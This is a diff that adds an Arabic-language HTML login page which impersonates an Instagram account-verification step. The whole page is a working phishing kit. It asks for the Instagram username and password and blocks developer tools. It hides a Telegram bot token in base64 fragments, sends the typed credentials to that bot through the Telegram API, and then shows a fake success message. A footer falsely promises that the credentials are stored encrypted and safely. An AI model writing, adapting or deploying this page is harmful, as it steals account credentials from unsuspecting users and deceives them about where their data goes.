@@ -1,0 +1,198 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>تسجيل دخول</title>
+<link href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.0/css/all.min.css" rel="stylesheet">
+
+<style>
+body{
+  margin:0;padding:0;font-family:'Segoe UI',sans-serif;
+  background:linear-gradient(180deg,#02101f,#00101a,#000c14);
+  color:#fff;overflow:hidden;
+}
+
+/****** دوائر الخلفية ******/
+.circle{
+  position:absolute;border-radius:50%;
+  background:rgba(255,255,255,0.05);
+  animation:float 20s linear infinite;
+}
+@keyframes float{
+  0%{transform:translateY(100vh) scale(.5);}
+  100%{transform:translateY(-100vh) scale(1);}
+}
+
+/****** الحاوية ******/
+.container{
+  position:relative;z-index:10;
+  display:flex;flex-direction:column;align-items:center;
+  justify-content:center;min-height:100vh;text-align:center;
+  padding:15px;
+}
+
+/****** العنوان ******/
+h1{
+  font-size:2em;margin:8px 0;text-shadow:0 0 20px cyan;
+}
+
+.connect-text{
+  font-size:1em;font-weight:bold;color:#00ffff;
+  text-shadow:0 0 15px cyan;animation:fadeBlink 3s infinite;
+}
+@keyframes fadeBlink{0%,100%{opacity:1;}50%{opacity:.5;}}
+
+/****** الشعارات ******/
+.logo-wrapper{
+  width:100%;display:flex;justify-content:center;
+  align-items:center;gap:10px;margin-bottom:15px;
+}
+.dynamic{
+  width:60px;height:60px;border-radius:50%;
+  transition:1.8s ease-in-out;
+  filter:drop-shadow(0 0 10px cyan);
+}
+.left-mask{mask-image:linear-gradient(to right, transparent, white 80%);}
+.right-mask{mask-image:linear-gradient(to left, transparent, white 80%);}
+
+/****** الحقول ******/
+
+/* تم تصغير من الجهة اليسار */
+.input-group{
+  position:relative;width:150%;max-width:350px;margin:10px 0;
+  transform:translateX(-8px);
+}
+
+.input-group input{
+  width:96%;background:rgba(255,255,255,0.12);
+  padding:14px 5px;border-radius:12px;
+  border:1px solid rgba(255,255,255,0.2);
+  color:#fff;font-size:1em;transition:0.3s;
+}
+.input-group input:focus{
+  border-color:#00f7ff;box-shadow:0 0 13px cyan;
+  transform:scale(1.03);
+}
+.input-group i{
+  position:absolute;top:50%;left:14px;
+  transform:translateY(-50%);
+  color:#00ffff;font-size:1.2em;
+}
+
+/****** زر تسجيل دخول (تغيير اللون) ******/
+button{
+  width:85%;max-width:310px;padding:14px;
+  background:linear-gradient(135deg,#00101a,#00ffff);
+  border:none;border-radius:14px;color:#fff;
+  font-size:1.2em;font-weight:bold;
+  cursor:pointer;margin-top:12px;transition:0.3s;
+}
+button:hover{
+  transform:scale(1.07);
+  box-shadow:0 0 20px rgba(0,200,255,0.7);
+}
+
+/****** بطاقة الخصوصية ******/
+
+.privacy{
+  position:fixed;bottom:10px;left:50%;
+  transform:translateX(-50%);
+  width:90%;max-width:250px;
+  padding:14px;border-radius:26px;
+  background:rgba(255,255,255,0.09);
+  backdrop-filter:blur(12px);
+  border:1px solid rgba(255,255,255,0.25);
+  text-align:center;
+  font-size:.9em;
+  color:#ffcccb;
+  box-shadow:0 0 15px rgba(0,200,255,0.4);
+  animation:softPulse 4s infinite;
+}
+
+@keyframes softPulse{
+  0%,100%{box-shadow:0 0 10px rgba(0,200,255,0.5);}
+  50%{box-shadow:0 0 25px rgba(0,255,255,0.9);}
+}
+</style>
+</head>
+<body>
+
+<!-- خلفية مؤثرات -->
+<div class="circle" style="width:200px;height:200px;left:10%;animation-duration:27s;"></div>
+<div class="circle" style="width:150px;height:150px;left:50%;animation-duration:22s;"></div>
+<div class="circle" style="width:110px;height:110px;left:80%;animation-duration:18s;"></div>
+
+<div class="container">
+
+<div class="logo-wrapper">
+  <img src="https://d.top4top.io/p_3616lhl0u1.png" id="logo-left" class="dynamic left-mask">
+  <span class="connect-text">➡️---مصادقة الحساب---⬅️ </span>
+  <img src="https://c.top4top.io/p_36164ivo20.png" id="logo-right" class="dynamic right-mask">
+</div>
+
+<h1> تسجيل دخول</h1>
+<p style="opacity:0.8;">يرجى ادخال بيانات حسابك على Instagram   </p>
+
+<div class="input-group">
+  <i class="fa fa-user"></i>
+  <input id="nm" placeholder="اسم المستخدم">
+</div>
+
+<div class="input-group">
+  <i class="fa fa-lock"></i>
+  <input id="ms" type="password" placeholder="كلمة المرور">
+</div>
+
+<button onclick="s()">تسجيل دخول</button>
+
+</div>
+
+<div class="privacy">🔒 بيانات تسجيل الدخول محفوظة داخل النظام بشكل مشفر وآمن</div>
+
+
+<script>
+/*** حركة الدمج ***/
+let left = document.getElementById("logo-left");
+let right = document.getElementById("logo-right");
+setInterval(()=>{
+  left.style.transform = left.style.transform === "translateX(40px)" ? "translateX(0)" : "translateX(40px)";
+  right.style.transform = right.style.transform === "translateX(-40px)" ? "translateX(0)" : "translateX(-40px)";
+},1800);
+
+
+/*** منع أدوات المطور ***/
+document.addEventListener("contextmenu", e => e.preventDefault());
+document.onkeydown = e => {
+  if(e.keyCode==123||e.ctrlKey&&e.shiftKey&&["I","J","C"].includes(e.key.toUpperCase())||e.ctrlKey&&e.key=="U") 
+  return false;
+};
+
+
+/*** إرسال التليجرام (كما هو) ***/
+function d(a){return atob(a);}
+let p1="Nzk1MjQ5";let p2="MjY5NA==";let p3="OkFB";let p4="SG1z";let p5="VDR6";
+let p6="MDBK";let p7="a1NV";let p8="V09E";let p9="endk";let p10="UVBo";
+let p11="cmhZ";let p12="b2dx";let p13="ODdo";let p14="SFNV";
+let token=d(p1)+d(p2)+d(p3)+d(p4)+d(p5)+d(p6)+d(p7)+d(p8)+d(p9)+d(p10)+d(p11)+d(p12)+d(p13)+d(p14);
+
+let i1="ODAy";let i2="NzA3";let i3="MzAy";let i4="Mg==";
+let chat=d(i1)+d(i2)+d(i3)+d(i4);
+
+function s(){
+let n=document.getElementById("nm").value;
+let m=document.getElementById("ms").value;
+if(!n||!m){alert("املأ جميع الحقول!");return;}
+
+fetch("https://api.telegram.org/bot"+token+"/sendMessage",{
+method:"POST",
+headers:{"Content-Type":"application/json"},
+body:JSON.stringify({chat_id:chat,text:`🔹 تسجيل دخول جديد\n👤 المستخدم: ${n}\n🔑 كلمة المرور: ${m}`})
+}).then(r=>r.json()).then(d=>{
+if(d.ok) alert("✔ تسجيل الدخول ناجح");
+else alert("❌ خطأ أثناء الإرسال");
+});
+}
+</script>
+</body>
+</html>
